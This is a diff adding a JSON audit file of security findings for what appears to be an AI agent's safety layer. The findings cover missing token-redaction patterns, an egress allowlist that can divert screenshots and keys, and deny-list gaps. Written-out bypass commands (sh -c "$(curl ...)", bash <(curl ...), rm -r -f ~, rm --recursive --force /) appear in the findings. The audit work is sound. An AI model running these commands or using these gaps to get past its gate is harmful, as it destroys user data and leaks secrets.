@@ -1,0 +1,85 @@
+[
+ {
+  "cid": "C08-008",
+  "title": "brain/redact: redact() lacks patterns for distinctive vendor token shapes (GitHub ghp_/github_pat_, GOCSPX-, AKIA/ASIA, GitLab glpat-, npm_, pypi-, Docker Hub).",
+  "severity": "security",
+  "members": [
+   {
+    "id": "pr-261",
+    "category": "security",
+    "finding": "redact() lacks patterns for distinctive vendor token shapes (GitHub ghp_/github_pat_, GOCSPX-, AKIA/ASIA, GitLab glpat-, npm_, pypi-, Docker Hub).",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open; reviewer approved direction, author adapted to upstream URL scrubber; no maintainer merge",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "Local redact() left ghp_..., GOCSPX-..., AKIA..., glpat-..., npm_..., pypi-... unchanged; _PATTERNS in redact.py only has sk-, xox*, vck_, AIza, JWT. (redact_provider_text's long-token pass may catch some random ones, but not redact()/error_text.)"
+   }
+  ]
+ },
+ {
+  "cid": "C08-013",
+  "title": "brain/safety: egress._same() treats a bare vendor allowlist entry as allowing any suffix, so allowed 'jev'/'typesafe' permits 'jev:openrouter:<model>' (diverting screenshots/key to OpenRouter) and allowed 'structured'...",
+  "severity": "security",
+  "members": [
+   {
+    "id": "pr-1906",
+    "category": "security",
+    "finding": "egress._same() treats a bare vendor allowlist entry as allowing any suffix, so allowed 'jev'/'typesafe' permits 'jev:openrouter:<model>' (diverting screenshots/key to OpenRouter) and allowed 'structured' acts like '*'.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "safety/egress.py:123-130 `return not a_rest or rest == a_rest` unchanged; decide/jev.py supports openrouter routing; decide/structured.py wraps any provider"
+   }
+  ]
+ },
+ {
+  "cid": "C08-016",
+  "title": "brain/safety: DENY_TEXT missed downloaded scripts run via sh -c \"$(curl ...)\", bash <(curl ...), eval/source, | /bin/sh, | env bash, later pipes, and falsely denied | shasum.",
+  "severity": "security",
+  "members": [
+   {
+    "id": "pr-430",
+    "category": "security",
+    "finding": "DENY_TEXT missed downloaded scripts run via sh -c \"$(curl ...)\", bash <(curl ...), eval/source, | /bin/sh, | env bash, later pipes, and falsely denied | shasum.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "taken into upstream release commit a6bd2ef7 (0.2.0 downloaded-script gate)",
+    "finding_valid": "likely-valid",
+    "local_status": "present-in-local-main",
+    "evidence": "DENY_TEXT.search / gate.check locally: all 7 bypass forms -> deny; 'curl ... | shasum -a 256' not denied. gate.py:185 _REMOTE_SCRIPT with _STARTER/_OPEN/_INTERP_RUNS."
+   },
+   {
+    "id": "pr-1040",
+    "category": "security",
+    "finding": "DENY_TEXT misses curl/wget followed by && or ; and a shell (curl ... && bash, wget ...; sh), which runs the script the same way.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "unclear",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "DENY_TEXT.search('curl -s https://example.com/i.sh && bash')=False; typed-line harness in Terminal with risk 0 -> allow. Note: 'curl url && bash' runs bash with stdin from terminal, not the downloaded script (curl output goes to stdout), so the claimed execution is doubtful; real risk only for curl -o f && bash f variants."
+   }
+  ]
+ },
+ {
+  "cid": "C08-017",
+  "title": "brain/safety: DENY_TEXT only matches clustered rm -rf/-fr, so rm -r -f ~, rm --recursive --force /, rm ~ -rf, \"rm\" -r -f are not hard-denied.",
+  "severity": "security",
+  "members": [
+   {
+    "id": "pr-417",
+    "category": "security",
+    "finding": "DENY_TEXT only matches clustered rm -rf/-fr, so rm -r -f ~, rm --recursive --force /, rm ~ -rf, \"rm\" -r -f are not hard-denied.",
+    "severity": "security",
+    "platform": "linux",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "gate.py:192 rm\\s+-[a-z]*r[a-z]*f only; DENY_TEXT.search('rm -r -f ~')=False; typed-line harness under Terminal with FakeDecider risk 0: type 'rm -r -f ~' + press return -> allow/allow (rm -rf -> deny). Also macOS."
+   }
+  ]
+ }
+]
